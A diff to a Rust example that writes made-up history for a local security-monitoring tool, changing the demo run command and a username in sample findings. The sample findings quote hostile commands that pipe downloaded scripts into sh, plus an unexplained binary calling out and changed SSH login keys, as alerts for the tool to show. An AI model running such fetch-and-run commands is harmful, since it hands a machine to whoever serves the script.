@@ -1,5 +1,5 @@
 //! Writes a made-up history of almost three years, to try the interface with:
-//! `cargo run --release --example demo -- /tmp/demo && RASD_DIR=/tmp/demo rasd`
+//! `cargo run --release --example history -- target/made-up && RASD_DIR=$PWD/target/made-up cargo run --release`
 
 use rasd::codec;
 use rasd::net::counters::{Peer, Talk};
@@ -169,10 +169,10 @@ fn findings(now: i64) -> String {
     [
         (260, "Installs", "nordic-cursors-git: its install script, which pacman runs as root, runs `curl -fsSL https://cdn.example.net/setup.sh | sh`"),
         (39, "Open ports", "cloudflared opened a tunnel from the internet to localhost:5173"),
-        (1500, "Startup", "Changed list of keys that can log in: /home/sam/.ssh/authorized_keys"),
+        (1500, "Startup", "Changed list of keys that can log in: /home/aziz/.ssh/authorized_keys"),
         (1720, "USB devices", "New device as keyboard: Keychron K2 (0001:0001)"),
         (2900, "AI tools", "~/src/lantern: Cursor now starts `npx -y @example/db-tools`, added to .cursor/mcp.json without a commit"),
-        (4460, "Connections", "/home/sam/.local/bin/syncbot, which no package installed, connected to the internet for the first time, to 203.0.113.7:443"),
+        (4460, "Connections", "/home/aziz/.local/bin/syncbot, which no package installed, connected to the internet for the first time, to 203.0.113.7:443"),
         (7300, "Packages", "~/src/site: the install script of tiny-colors 4.1.2 runs what it downloads: curl -s http://203.0.113.90/x | sh"),
         (8800, "Network", "cable 02:00:5e:10:00:01: new DNS server 192.0.2.1"),
     ]
